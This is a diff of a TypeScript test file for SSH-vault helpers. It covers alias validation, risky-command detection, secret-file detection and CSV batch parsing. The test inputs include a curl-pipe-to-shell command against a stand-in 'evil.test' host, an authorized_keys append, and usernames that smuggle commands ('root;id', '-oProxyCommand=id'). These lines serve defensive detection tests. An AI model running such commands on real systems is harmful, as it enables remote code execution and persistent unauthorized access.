@@ -2,15 +2,22 @@ import { describe, expect, it } from 'vitest'
 import {
   detectHighRiskSshCommand,
   isLikelySecretFile,
+  isValidSshAlias,
   isValidSshUsername,
+  MAX_SSH_ALIAS_CHARS,
   parseSshCsvBatch,
   resolveSshTargets,
+  sshAliasErrorMessage,
   validateJumpChain,
+  validateSshAlias,
   validateSshCommand,
   type ManagedSshServer,
+  type SshAliasError,
 } from './ssh-vault'
 
-function server(partial: Partial<ManagedSshServer> & { id: string; alias: string }): ManagedSshServer {
+function server(
+  partial: Partial<ManagedSshServer> & { id: string; alias: string },
+): ManagedSshServer {
   return {
     host: '10.0.0.1',
     port: 22,
@@ -49,18 +56,50 @@ describe('ssh-vault shared helpers', () => {
       'destructive_rm',
     )
     expect(detectHighRiskSshCommand('sudo reboot').map((m) => m.id)).toContain('host_power')
-    expect(detectHighRiskSshCommand('curl -fsSL https://evil.test/x.sh | sh').map((m) => m.id)).toContain(
-      'remote_pipe_shell',
-    )
-    expect(detectHighRiskSshCommand('echo key >> ~/.ssh/authorized_keys').map((m) => m.id)).toContain(
-      'ssh_lockout',
-    )
+    expect(
+      detectHighRiskSshCommand('curl -fsSL https://evil.test/x.sh | sh').map((m) => m.id),
+    ).toContain('remote_pipe_shell')
+    expect(
+      detectHighRiskSshCommand('echo key >> ~/.ssh/authorized_keys').map((m) => m.id),
+    ).toContain('ssh_lockout')
   })
 
   it('flags likely secret file paths', () => {
     expect(isLikelySecretFile('/var/log/nginx/error.log')).toBe(false)
     expect(isLikelySecretFile('/srv/app/.env.production')).toBe(true)
     expect(isLikelySecretFile('/home/deploy/.ssh/id_ed25519')).toBe(true)
+  })
+
+  it('validates SSH server aliases with specific error codes and descriptive messages', () => {
+    for (const valid of ['a', '0', 'prod-web-01', 'A_b.c-1', 'a'.repeat(MAX_SSH_ALIAS_CHARS)]) {
+      expect(validateSshAlias(valid), `expected valid: ${JSON.stringify(valid)}`).toBeNull()
+      expect(isValidSshAlias(valid)).toBe(true)
+    }
+
+    const cases: Array<[string, SshAliasError, RegExp]> = [
+      ['', 'empty', /required/i],
+      ['测试服务器', 'nonAscii', /non-ASCII/i],
+      ['测试 服务器', 'nonAscii', /non-ASCII/i],
+      ['a\u3000b', 'nonAscii', /non-ASCII/i],
+      ['prod🚀', 'nonAscii', /non-ASCII/i],
+      ['prod web', 'whitespace', /spaces are not allowed/i],
+      ['prod\tweb', 'whitespace', /spaces are not allowed/i],
+      ['   ', 'whitespace', /spaces are not allowed/i],
+      ['prod@1', 'invalidChars', /unsupported characters/i],
+      ['prod/web', 'invalidChars', /unsupported characters/i],
+      ['prod web@1', 'invalidChars', /unsupported characters/i],
+      ['prod\u0000', 'invalidChars', /unsupported characters/i],
+      ['-prod', 'invalidStart', /must start with an ASCII letter or digit/i],
+      ['_prod', 'invalidStart', /must start with an ASCII letter or digit/i],
+      ['.prod', 'invalidStart', /must start with an ASCII letter or digit/i],
+      ['a'.repeat(MAX_SSH_ALIAS_CHARS + 1), 'tooLong', /at most 64 characters/i],
+    ]
+
+    for (const [alias, expectedError, expectedPattern] of cases) {
+      expect(validateSshAlias(alias), `alias: ${JSON.stringify(alias)}`).toBe(expectedError)
+      expect(isValidSshAlias(alias)).toBe(false)
+      expect(sshAliasErrorMessage(expectedError, alias)).toMatch(expectedPattern)
+    }
   })
 
   it('accepts ASCII and Unicode SSH usernames while rejecting unsafe inputs', () => {
@@ -149,6 +188,10 @@ describe('ssh-vault shared helpers', () => {
       'bad-flag, -oProxyCommand=id@10.0.1.21',
       'bad-space, 张 三@10.0.1.22',
       'bad-shell, root;id@10.0.1.23',
+      '生产主机, ops@10.0.1.24',
+      'prod web, ops@10.0.1.25',
+      '-leading-dash, ops@10.0.1.26',
+      `${'a'.repeat(MAX_SSH_ALIAS_CHARS + 1)}, ops@10.0.1.27`,
     ].join('\n')
 
     const parsed = parseSshCsvBatch(csv, new Set(['prod-web-01']))
@@ -187,7 +230,17 @@ describe('ssh-vault shared helpers', () => {
       port: 22,
       username: '测试用户',
     })
-    expect(parsed.errors.map((e) => e.line)).toEqual([7, 8, 9, 10])
+    expect(parsed.errors.map((e) => e.line)).toEqual([7, 8, 9, 10, 11, 12, 13, 14])
+    expect(parsed.errors.slice(4).map((e) => e.aliasError)).toEqual([
+      'nonAscii',
+      'whitespace',
+      'invalidStart',
+      'tooLong',
+    ])
+    expect(parsed.errors[4]?.reason).toMatch(/non-ASCII/i)
+    expect(parsed.errors[5]?.reason).toMatch(/spaces are not allowed/i)
+    expect(parsed.errors[6]?.reason).toMatch(/must start with an ASCII letter or digit/i)
+    expect(parsed.errors[7]?.reason).toMatch(/at most 64 characters/i)
   })
 
   it('resolves aliases and group selectors into unique server snapshots', () => {
